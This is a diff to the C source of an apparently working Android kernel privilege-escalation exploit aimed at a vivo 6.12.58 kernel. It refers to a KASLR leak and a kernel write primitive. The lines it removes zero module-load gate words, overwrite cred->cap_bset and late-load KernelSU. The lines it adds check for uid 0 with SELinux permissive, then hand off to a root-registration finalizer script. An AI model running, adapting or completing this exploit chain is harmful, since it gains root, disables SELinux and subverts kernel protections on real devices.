@@ -1510,7 +1510,7 @@ quarantine:
 /* ------------------------------------------------------------------ main */
 
 #include "stageb.inc"
-#include "lateload.inc"
+#include "window.inc"
 
 static uint64_t read_cap_eff(void)
 {
@@ -1683,8 +1683,6 @@ int main(int argc, char **argv)
         fprintf(stderr, "[-] filter build failed\n");
         return 1;
     }
-    if (resolve_manager() != 0)
-        sb_log("[*] manager resolve failed pkg=%s\n", g_mgr_pkg);
 
     /* Stage A: KASLR leak — sweep the timing knobs over all 4 CPU
      * rotations (16 delays x 3 leads x 4 qlags x 2 vlags = 384). */
@@ -1971,144 +1969,66 @@ int main(int argc, char **argv)
     sb_log("[*] early exec probe:\n");
     dump_cmd("  ex0| ", "id; grep -E '^(Uid|Gid|Cap)' /proc/self/status");
 
-    /* --- 99490 (PD2505 6.12.58) late-load stages --- */
+    /* --- 统一收尾边界（9.720）：打穿到 uid=0 且 SELinux permissive 实测成立即停，
+     * 不再在本进程内做任何 99490 late-load / 内联装载；注册与恢复 enforcing 交统一
+     * finalizer（EK_FINALIZE_SH，由 App 部署并导出同一份 EXTRACTKIT_* 环境）。 */
     {
-        uint64_t nhle_rt = g_prof.sym_module_notify_list + slide +
-                           g_prof.module_notify_head_off;
-        uint64_t phle_addr = 0, phle_val = 0, nhle_val = 0;
-
-        if (gateleak(&phle_addr, &phle_val) != 0) {
-            sb_log("GATE_FAIL gateleak\n");
+        char eb = '?';
+        int efd = open("/sys/fs/selinux/enforce", O_RDONLY | O_CLOEXEC);
+        if (efd >= 0) {
+            if (read(efd, &eb, 1) != 1)
+                eb = '?';
+            close(efd);
+        }
+        uint64_t capeff = read_cap_eff();
+        if (getuid() != 0 || geteuid() != 0 || eb != '0') {
+            sb_log("CHAIN_FAIL uid=%d euid=%d enforce=%c capeff=%#" PRIx64 "\n",
+                   (int)getuid(), (int)geteuid(), eb, capeff);
+            fflush(stdout);
             for (;;)
                 pause();
         }
-        if (kread_addrs(&nhle_rt, 1, &nhle_val) != 0) {
-            sb_log("GATE_FAIL kread nhle\n");
+        sb_log("[+] window verified: uid=0 euid=0 enforce=0 capeff=%#" PRIx64 "\n",
+               capeff);
+        fflush(stdout);
+        const char *fin = getenv("EK_FINALIZE_SH");
+        if (!fin || fin[0] != '/' || strlen(fin) >= 512) {
+            sb_log("FINALIZER_FAIL missing EK_FINALIZE_SH\n");
+            fflush(stdout);
             for (;;)
                 pause();
         }
-        sb_log("[*] gate: phle=%#" PRIx64 " orig=%#" PRIx64
-               " nhle=%#" PRIx64 " orig=%#" PRIx64 "\n",
-               phle_addr, phle_val, nhle_rt, nhle_val);
-
-        /* Zero both vivo module-load gate words; the primitive subtracts,
-         * so delta = old word (skipped when already zero). */
-        {
-            struct gate_goal {
-                uint64_t target;
-                uint32_t delta;
-                const char *name;
-            } gg[4];
-
-            gg[0].target = phle_addr;
-            gg[0].delta = (uint32_t)phle_val;
-            gg[0].name = "phle.lo";
-            gg[1].target = phle_addr + 4;
-            gg[1].delta = (uint32_t)(phle_val >> 32);
-            gg[1].name = "phle.hi";
-            gg[2].target = nhle_rt;
-            gg[2].delta = (uint32_t)nhle_val;
-            gg[2].name = "nhle.lo";
-            gg[3].target = nhle_rt + 4;
-            gg[3].delta = (uint32_t)(nhle_val >> 32);
-            gg[3].name = "nhle.hi";
-            for (i = 0; i < 4; i++) {
-                if (gg[i].delta == 0) {
-                    sb_log("[*] gate %s already zero\n", gg[i].name);
-                    continue;
-                }
-                if (!do_stage_b_write(slide, gg[i].target, gg[i].delta,
-                                      gg[i].name, filter, cpus)) {
-                    sb_log("WRITE_FAIL %s\n", gg[i].name);
-                    for (;;)
-                        pause();
-                }
-            }
+        pid_t fp = fork();
+        if (fp == 0) {
+            execl("/system/bin/sh", "sh", fin, (char *)NULL);
+            execl("/bin/sh", "sh", fin, (char *)NULL);
+            _exit(127);
         }
-        {
-            uint64_t addrs[2], vals[2];
-
-            addrs[0] = phle_addr;
-            addrs[1] = nhle_rt;
-            if (kread_addrs(addrs, 2, vals) != 0 || vals[0] || vals[1]) {
-                sb_log("GATE_FAIL verify phle=%#" PRIx64 " nhle=%#" PRIx64
-                       "\n", vals[0], vals[1]);
-                for (;;)
-                    pause();
-            }
-            sb_log("[+] gates zeroed\n");
-        }
-
-        /* cap_bset -> 0xffffffffffffffff so execve as euid 0 recomputes
-         * permitted/effective from bset (99490 exec-keeps-caps shape). */
-        {
-            uint64_t cb0 = read_status_cap("CapBnd:");
-            uint32_t dlo = (uint32_t)((uint32_t)cb0 - 0xffffffffU);
-            uint32_t dhi =
-                (uint32_t)((uint32_t)(cb0 >> 32) - 0xffffffffU);
-
-            sb_log("[*] CapBnd before=%#" PRIx64 "\n", cb0);
-            if (dlo &&
-                !do_stage_b_write(slide,
-                                  cred + g_prof.cred_cap_bset_off, dlo,
-                                  "cred->cap_bset.lo", filter, cpus)) {
-                sb_log("WRITE_FAIL cred->cap_bset.lo\n");
-                for (;;)
-                    pause();
-            }
-            if (dhi &&
-                !do_stage_b_write(slide,
-                                  cred + g_prof.cred_cap_bset_off + 4U,
-                                  dhi, "cred->cap_bset.hi", filter,
-                                  cpus)) {
-                sb_log("WRITE_FAIL cred->cap_bset.hi\n");
-                for (;;)
-                    pause();
-            }
-            cb0 = read_status_cap("CapBnd:");
-            sb_log("[*] CapBnd after=%#" PRIx64 "\n", cb0);
-            if (cb0 != UINT64_C(0xffffffffffffffff)) {
-                sb_log("VERIFY_FAIL capbnd=%#" PRIx64 "\n", cb0);
-                for (;;)
-                    pause();
-            }
-        }
-
-        /* Private mount ns: live kallsyms view (link + slide) and a
-         * writable kptr_restrict dummy for the stock ksud. */
-        if (build_live_kallsyms(slide) != 0) {
-            sb_log("VIEW_FAIL ksyms build\n");
+        if (fp < 0) {
+            sb_log("FINALIZER_FAIL fork errno=%d\n", errno);
+            fflush(stdout);
             for (;;)
                 pause();
         }
-        {
-            int fd = open(KPTR_DUMMY_PATH, O_WRONLY | O_CREAT | O_TRUNC,
-                          0644);
-
-            if (fd >= 0) {
-                (void)!write(fd, "2", 1);
-                close(fd);
-            }
-        }
-        if (setup_view_ns() != 0) {
-            sb_log("VIEW_FAIL ns\n");
+        int fst = 0;
+        pid_t wr;
+        do {
+            wr = waitpid(fp, &fst, 0);
+        } while (wr < 0 && errno == EINTR);
+        if (wr != fp || !WIFEXITED(fst) || WEXITSTATUS(fst) != 0) {
+            sb_log("FINALIZER_FAIL rc=%d sig=%d\n",
+                   WIFEXITED(fst) ? WEXITSTATUS(fst) : -1,
+                   WIFSIGNALED(fst) ? WTERMSIG(fst) : 0);
+            fflush(stdout);
             for (;;)
                 pause();
         }
-        if (!g_ksud_path[0]) {
-            sb_log("VIEW_FAIL no ksud\n");
-            for (;;)
-                pause();
-        }
-        sb_log("[*] manager=%s ksud=%s\n", g_mgr_pkg, g_ksud_path);
-        sb_log("[*] exec caps probe:\n");
-        dump_cmd("  ex| ", "id; grep -E '^(Uid|Gid|Cap)' /proc/self/status");
-        {
-            int live = ksu_late_load();
-
-            sb_log("LATE_LOAD_END live=%d\n", live);
-        }
+        /* 只有统一 finalizer 成功回读 enforce=1 且注册证据成立才走到这里。 */
+        sb_log("[+] uid=0 enforce=0 handoff verified\n");
+        sb_log("[+] ksu ready\n");
+        fflush(stdout);
     }
+    /* 保持本进程（及其内核对象）存活，由 uid 2000 的驱动脚本收尾。 */
     for (;;)
         pause();
 }
